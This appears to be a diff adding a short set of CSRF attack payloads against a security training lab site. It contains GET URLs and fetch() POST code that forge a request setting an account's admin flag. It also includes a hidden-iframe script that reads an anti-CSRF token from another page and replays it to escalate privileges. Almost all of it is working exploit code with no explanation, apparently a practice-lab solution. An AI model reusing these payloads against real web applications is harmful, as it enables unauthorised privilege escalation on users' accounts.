@@ -1,0 +1,17 @@
+https://lab.eqst.co.kr:8442/bbs11/updateGetAuth?loginId=adidas%40gmail.com&adminYn=2
+
+const url = 'https://lab.eqst.co.kr:8442/bbs11/updatePostAuth';const data ='loginId=adidas%40gmail.com&adminYn=2';fetch(url, {  method: 'POST',  headers: {    // 폼 데이터 형식임을 명시합니다.    'Content-Type': 'application/x-www-form-urlencoded',  },  body: data
+}).then(response => {  if (response.ok) {    return response.text(); // 응답이 텍스트일 경우  }  throw new Error('Network response was not ok.');}).then(result => {  console.log('성공:', result);}).catch(error => {  console.error('에러 발생:', error);});
+
+https://lab.eqst.co.kr:8442/bbs11/updateGetAuth?confirm=click_ok&loginId=adidas%40gmail.com&adminYn=2
+
+<iframe src="https://lab.eqst.co.kr:8442/community15/authpage"></iframe>
+<script></script>
+
+https://lab.eqst.co.kr:8442/bbs11/updateTokenAuth?csrf_token=98AlJgbCojHgFSOowCgN&loginId=adidas%40gmail.com&adminYn=2
+
+
+const iframe = document.createElement('iframe');iframe.src = 'https://lab.eqst.co.kr:8442/community15/authpage';iframe.style.display = 'none';
+document.body.appendChild(iframe);iframe.onload = function() {try {        const iframeDoc = iframe.contentDocument || iframe.contentWindow.document;const inputElement = iframeDoc.querySelector('input[name="test_value"]');if (inputElement) {const tokenValue = inputElement.value;console.log('가져온 test_value:', tokenValue);const loginId = 'adidas%40gmail.com';const adminYn = '2'; const requestUrl =`https://lab.eqst.co.kr:8442/bbs11/updateTokenAuth?test_value=${encodeURIComponent(tokenValue)}&loginId=${loginId}&adminYn=${adminYn}`;                      fetch(requestUrl).then(response => {console.log('요청전송완료. 상태코드:', response.status);document.body.removeChild(iframe);}) .catch(error => {console.error('요청 에러 발생:', error);});} else {console.error('iframe 내에서 test_value 요소찾을수없음.');}} catch (e) {console.error('iframe 접근불가. (CORS 확인필요):', e);}};
+
+
